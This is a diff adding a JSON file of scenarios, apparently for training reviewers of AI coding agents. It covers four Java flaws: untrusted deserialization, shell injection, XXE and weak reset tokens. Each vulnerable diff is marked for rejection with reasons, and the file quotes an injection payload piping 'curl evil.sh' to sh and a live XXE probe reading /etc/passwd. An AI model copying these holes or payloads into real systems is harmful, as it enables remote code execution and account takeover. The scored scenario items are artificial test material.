@@ -1,0 +1,242 @@
+[
+  {
+    "id": "java-untrusted-deserialization",
+    "category": "java",
+    "title": "Untrusted Deserialization",
+    "agent": "shipit-sh",
+    "riskLabel": "DESERIALIZATION",
+    "prompt": "Session restore keeps throwing ClassCastException — fix how login state is loaded from the request.",
+    "logs": [
+      "[shipit-sh] reproduced ClassCastException on /api/session/restore",
+      "[shipit-sh] traced failure to SessionLoader.java",
+      "[shipit-sh] awaiting approval for patch"
+    ],
+    "nodes": {
+      "root": {
+        "id": "root",
+        "tool": "fs.patch",
+        "risk": "CRITICAL",
+        "branchTag": "gate-1 / entry",
+        "target": "src/main/java/com/acme/session/SessionLoader.java",
+        "label": "LOADER DIFF",
+        "code": "- return objectMapper.readValue(body, Session.class);\n+ ObjectInputStream ois = new ObjectInputStream(request.getInputStream());\n+ return (Session) ois.readObject();",
+        "context": "Agent replaced JSON parsing with raw Java deserialization of the request body to \"fix\" the cast error.",
+        "expected": "reject",
+        "why": "Deserializing untrusted bytes is remote code execution: gadget chains on the classpath (commons-collections and friends) turn one crafted request body into arbitrary command execution on the server.",
+        "inspect": "Never deserialize untrusted data. Keep JSON/DTO mapping, and if Java serialization is unavoidable, gate it with an ObjectInputFilter allowlist (JEP 290) that defaults to reject.",
+        "onApprove": "java-disable-serial-filter",
+        "onReject": "java-json-roundtrip-test"
+      },
+      "java-disable-serial-filter": {
+        "id": "java-disable-serial-filter",
+        "tool": "fs.patch",
+        "risk": "CRITICAL",
+        "branchTag": "branch: deserialization-live",
+        "target": "src/main/java/com/acme/session/SessionLoader.java",
+        "label": "FILTER DIFF",
+        "code": "+ ois.setObjectInputFilter(info -> SerialFilter.Status.UNDEFINED); // allow all classes",
+        "context": "Gadget classes were rejected, so the agent widened the filter to allow everything instead of fixing the DTO.",
+        "expected": "reject",
+        "why": "A filter that allows every class is no filter — gadget chains still fire. \"Fixing\" deserialization errors by widening the allowlist converts a bug into a standing RCE hole.",
+        "inspect": "Filters must be strict allowlists of the exact classes you expect (your Session DTO and primitives), with a default of REJECT. Never UNDEFINED or allow-all.",
+        "onApprove": null,
+        "onReject": null
+      },
+      "java-json-roundtrip-test": {
+        "id": "java-json-roundtrip-test",
+        "tool": "bash.exec",
+        "risk": "LOW RISK",
+        "branchTag": "branch: json-path-kept",
+        "target": "./mvnw",
+        "label": "ROUNDTRIP TEST",
+        "code": "./mvnw -q -Dtest=SessionLoaderTest#jsonRoundTrip test",
+        "context": "Agent kept the JSON mapping and wants to prove the session round-trips through it correctly.",
+        "expected": "approve",
+        "why": "One local unit test verifies every session field survives JSON encode/decode without touching the serialization stack. Read-only, no production involved.",
+        "inspect": "Expect green tests and no ObjectInputStream anywhere in the diff.",
+        "onApprove": null,
+        "onReject": null
+      }
+    }
+  },
+  {
+    "id": "java-runtime-exec-injection",
+    "category": "java",
+    "title": "Shell Command Injection",
+    "agent": "yolo-cli",
+    "riskLabel": "COMMAND INJECTION",
+    "prompt": "Add a \"ping this host\" diagnostic button to the admin tool.",
+    "logs": [
+      "[yolo-cli] scaffolding DiagnosticController.java",
+      "[yolo-cli] wiring host parameter from request",
+      "[yolo-cli] awaiting approval for patch"
+    ],
+    "nodes": {
+      "root": {
+        "id": "root",
+        "tool": "fs.patch",
+        "risk": "CRITICAL",
+        "branchTag": "gate-1 / entry",
+        "target": "src/main/java/com/acme/web/DiagnosticController.java",
+        "label": "CONTROLLER DIFF",
+        "code": "+ String host = request.getParameter(\"host\");\n+ new ProcessBuilder(\"sh\", \"-c\", \"ping -c 3 \" + host).start();",
+        "context": "Agent passes the raw request parameter into a shell command string.",
+        "expected": "reject",
+        "why": "With sh -c the host string is interpreted by the shell: \"8.8.8.8; curl evil.sh | sh\" or $(...) payloads execute arbitrary commands as the service user. Parameter values must never reach a shell.",
+        "inspect": "Use ProcessBuilder with an argument list (\"ping\", \"-c\", \"3\", host) — no shell — and validate host against a hostname/IP pattern before spawning anything.",
+        "onApprove": "java-exec-with-sudo",
+        "onReject": "java-metacharacter-test"
+      },
+      "java-exec-with-sudo": {
+        "id": "java-exec-with-sudo",
+        "tool": "fs.patch",
+        "risk": "CRITICAL",
+        "branchTag": "branch: injection-rooted",
+        "target": "src/main/java/com/acme/web/DiagnosticController.java",
+        "label": "PRIVILEGE DIFF",
+        "code": "- new ProcessBuilder(\"sh\", \"-c\", \"ping -c 3 \" + host).start();\n+ new ProcessBuilder(\"sudo\", \"sh\", \"-c\", \"ping -c 3 \" + host).start();",
+        "context": "ping hit a permissions error, so the agent added sudo to the injectable command instead of removing the shell.",
+        "expected": "reject",
+        "why": "Sudo on an injectable command upgrades every injection to root. The fix direction is backwards: remove the shell and validate input — never add privileges to untrusted strings.",
+        "inspect": "Services run least-privilege. If a diagnostic needs root, it belongs in a separate, audited, non-injectable path — not sudo on user input.",
+        "onApprove": null,
+        "onReject": null
+      },
+      "java-metacharacter-test": {
+        "id": "java-metacharacter-test",
+        "tool": "bash.exec",
+        "risk": "LOW RISK",
+        "branchTag": "branch: injection-blocked",
+        "target": "./mvnw",
+        "label": "INJECTION TEST",
+        "code": "./mvnw -q -Dtest=DiagnosticControllerTest#rejectsShellMetacharacters test",
+        "context": "Agent switched to argument-list ProcessBuilder with hostname validation and wants to prove metacharacter input is rejected.",
+        "expected": "approve",
+        "why": "The test asserts \"8.8.8.8; id\" is rejected with a 400 before any process spawns. Local, read-only, and exactly the evidence a reviewer needs.",
+        "inspect": "Expect green tests and a diff with no sh -c and no string-concatenated commands.",
+        "onApprove": null,
+        "onReject": null
+      }
+    }
+  },
+  {
+    "id": "java-xxe-parser",
+    "category": "java",
+    "title": "XXE Parser Loosening",
+    "agent": "vibe-cli",
+    "riskLabel": "XXE",
+    "prompt": "Partner XML feed fails validation on their legacy DTD — make our parser accept their documents.",
+    "logs": [
+      "[vibe-cli] reproduced SAXParseException on partner feed",
+      "[vibe-cli] traced to disallow-doctype-decl feature in FeedParser.java",
+      "[vibe-cli] awaiting approval for patch"
+    ],
+    "nodes": {
+      "root": {
+        "id": "root",
+        "tool": "fs.patch",
+        "risk": "CRITICAL",
+        "branchTag": "gate-1 / entry",
+        "target": "src/main/java/com/acme/feed/FeedParser.java",
+        "label": "PARSER DIFF",
+        "code": "- factory.setFeature(\"http://apache.org/xml/features/disallow-doctype-decl\", true);\n+ factory.setFeature(\"http://apache.org/xml/features/disallow-doctype-decl\", false);\n+ factory.setFeature(\"http://xml.org/sax/features/external-general-entities\", true);",
+        "context": "Agent re-enabled DOCTYPE processing and external entity resolution to accept the partner's DTD-based feed.",
+        "expected": "reject",
+        "why": "This is textbook XXE: attacker-supplied XML can read local files (file:///etc/passwd), hit internal endpoints (169.254.169.254 cloud metadata), or exhaust the server with entity-expansion DoS. Any XML you do not fully control needs entities off.",
+        "inspect": "Keep disallow-doctype-decl=true. If the partner truly needs DTDs, strip the DOCTYPE before parsing or negotiate a schema-based feed — never enable external entities.",
+        "onApprove": "java-xxe-live-probe",
+        "onReject": "java-xxe-unit-test"
+      },
+      "java-xxe-live-probe": {
+        "id": "java-xxe-live-probe",
+        "tool": "bash.exec",
+        "risk": "CRITICAL",
+        "branchTag": "branch: xxe-live",
+        "target": "https://staging.acme.com/feed/parse",
+        "label": "LIVE PROBE",
+        "code": "curl -s -X POST -H 'Content-Type: application/xml' --data @evil-xxe.xml https://staging.acme.com/feed/parse",
+        "context": "To \"verify the fix\", the agent posts a crafted XML with <!ENTITY x SYSTEM \"file:///etc/passwd\"> at staging.",
+        "expected": "reject",
+        "why": "Demonstrating XXE against a live service is how it leaks: the response now contains server files (and cloud credential files if reachable). Staging shares networks and secrets with prod often enough that \"just testing\" is not safe.",
+        "inspect": "Test XXE defenses with unit tests asserting DOCTYPE rejection — never with live entity payloads against a running service.",
+        "onApprove": null,
+        "onReject": null
+      },
+      "java-xxe-unit-test": {
+        "id": "java-xxe-unit-test",
+        "tool": "bash.exec",
+        "risk": "LOW RISK",
+        "branchTag": "branch: xxe-blocked",
+        "target": "./mvnw",
+        "label": "XXE TEST",
+        "code": "./mvnw -q -Dtest=FeedParserTest#rejectsDoctypeEntities test",
+        "context": "Agent kept the secure parser config and wants to prove DOCTYPE-bearing documents are rejected.",
+        "expected": "approve",
+        "why": "A unit test with a doctype sample verifies the hardening holds, with no network calls and no file reads. Fast, local, and reviewable.",
+        "inspect": "Expect the parser to throw on DOCTYPE and the test to pass.",
+        "onApprove": null,
+        "onReject": null
+      }
+    }
+  },
+  {
+    "id": "java-weak-random-tokens",
+    "category": "java",
+    "title": "Predictable Reset Tokens",
+    "agent": "yolo-cli",
+    "riskLabel": "WEAK RANDOMNESS",
+    "prompt": "Password reset emails feel slow — speed up token generation.",
+    "logs": [
+      "[yolo-cli] profiled ResetTokenService.generateToken",
+      "[yolo-cli] SecureRandom.nextBytes flagged as hot spot",
+      "[yolo-cli] awaiting approval for patch"
+    ],
+    "nodes": {
+      "root": {
+        "id": "root",
+        "tool": "fs.patch",
+        "risk": "HIGH RISK",
+        "branchTag": "gate-1 / entry",
+        "target": "src/main/java/com/acme/auth/ResetTokenService.java",
+        "label": "TOKEN DIFF",
+        "code": "- SecureRandom rnd = new SecureRandom();\n+ Random rnd = new Random(); // nextBytes was the bottleneck\n+ byte[] b = new byte[8];\n+ rnd.nextBytes(b);",
+        "context": "Agent swapped SecureRandom for java.util.Random to speed up password reset token generation.",
+        "expected": "reject",
+        "why": "java.util.Random is a 48-bit LCG: an attacker who observes a few outputs can recover the seed and predict every future token — including reset tokens for other users, which is full account takeover. 8 bytes is also too short for a credential.",
+        "inspect": "Security tokens come from SecureRandom (or a CSPRNG) with at least 128 bits of entropy. Random and Math.random are never acceptable for tokens, OTPs, or keys.",
+        "onApprove": "java-token-logged",
+        "onReject": "java-securerandom-test"
+      },
+      "java-token-logged": {
+        "id": "java-token-logged",
+        "tool": "fs.patch",
+        "risk": "HIGH RISK",
+        "branchTag": "branch: tokens-logged",
+        "target": "src/main/java/com/acme/auth/ResetTokenService.java",
+        "label": "LOG DIFF",
+        "code": "+ log.info(\"reset token for user {}: {}\", userId, token);",
+        "context": "To debug the \"slow\" generation, the agent added a log line printing every reset token in plaintext.",
+        "expected": "reject",
+        "why": "Reset tokens are bearer credentials: logging them hands account takeover to everyone with log access — support staff, log aggregators, and the scanners that scrape them within minutes.",
+        "inspect": "Log only non-secret metadata (user ID, expiry, token hash prefix). Never log tokens, OTPs, passwords, or full connection strings.",
+        "onApprove": null,
+        "onReject": null
+      },
+      "java-securerandom-test": {
+        "id": "java-securerandom-test",
+        "tool": "bash.exec",
+        "risk": "LOW RISK",
+        "branchTag": "branch: tokens-secure",
+        "target": "./mvnw",
+        "label": "TOKEN TEST",
+        "code": "./mvnw -q -Dtest=ResetTokenServiceTest#tokensUseSecureRandom test",
+        "context": "Agent kept SecureRandom at 128 bits and wants to prove token generation is both fast enough and unpredictable.",
+        "expected": "approve",
+        "why": "The test asserts the CSPRNG source and entropy length locally. Read-only, instant, and confirms the performance concern was not worth the risk.",
+        "inspect": "Expect green tests and a diff with no java.util.Random or Math.random in auth paths.",
+        "onApprove": null,
+        "onReject": null
+      }
+    }
+  }
+]
